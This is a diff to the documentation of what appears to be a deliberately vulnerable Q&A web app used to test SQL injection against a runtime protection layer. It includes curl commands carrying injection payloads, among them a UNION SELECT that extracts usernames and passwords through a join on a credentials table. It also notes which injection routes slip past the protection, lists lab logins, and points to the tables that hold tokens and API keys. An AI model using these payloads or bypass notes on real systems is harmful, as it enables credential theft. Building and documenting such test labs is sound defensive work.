@@ -131,7 +131,7 @@ curl -sG "$P/search" --data-urlencode "q=SQL"         --data-urlencode rasp=bloc
 curl -sG "$P/search" --data-urlencode "q=' OR '1'='1" --data-urlencode rasp=detect | grep -c /questions/        # detect: runs, logged
 # Documented misses (RASP slips, by design — see rasp.py): second-order and in-DB SQL
 curl -sG "$P/feed"    --data-urlencode rasp=block            # second-order still injects
-curl -sG "$P/search" --data-urlencode "q=zzz' UNION SELECT id,username,password,title,department,bio,status FROM users-- -" --data-urlencode impl=proc --data-urlencode rasp=block  # proc still injects
+curl -sG "$P/search" --data-urlencode "q=zzz' UNION SELECT u.id,u.username,c.password,u.title,u.department,u.bio,u.status FROM users u JOIN credentials c ON c.user_id=u.id-- -" --data-urlencode impl=proc --data-urlencode rasp=block  # proc still injects
 tail /shared/rasp_audit.log   # JSON verdicts: intended_shape vs final_shape
 ```
 
@@ -197,7 +197,14 @@ is the measurement.
 
 ## 6. Credentials & schema quick-reference
 
-- Logins: `alice`/`alicepw`, `bob`/`bobpw`, `carol`/`carolpw` (app DB user: `portal`).
+- Logins: `alice`/`alicepw`, `bob`/`bobpw`, `carol`/`carolpw` (app DB user: `portal`);
+  the admin account is `dmccoy`.
+- **Passwords live in a separate `credentials` table** (`user_id -> password`), not in
+  `users`. Extraction joins it back: `... FROM users u JOIN credentials c ON c.user_id=u.id`.
+- The schema is a realistic ~16-table Q&A app (users, credentials, roles, user_roles,
+  sessions, questions, answers, comments, tags, question_tags, votes, api_keys,
+  password_resets, audit_log, notifications, settings) — plenty to enumerate, and
+  several tables hold secrets (passwords, session tokens, API keys, reset tokens).
 - `questions` search selects **7** columns (`id,title,body,author,tags,score,created_at`)
   — UNION payloads must supply 7.
 - SQL-comment style in the browser: `-- -` (dash space dash); don't use `#` in the URL bar.
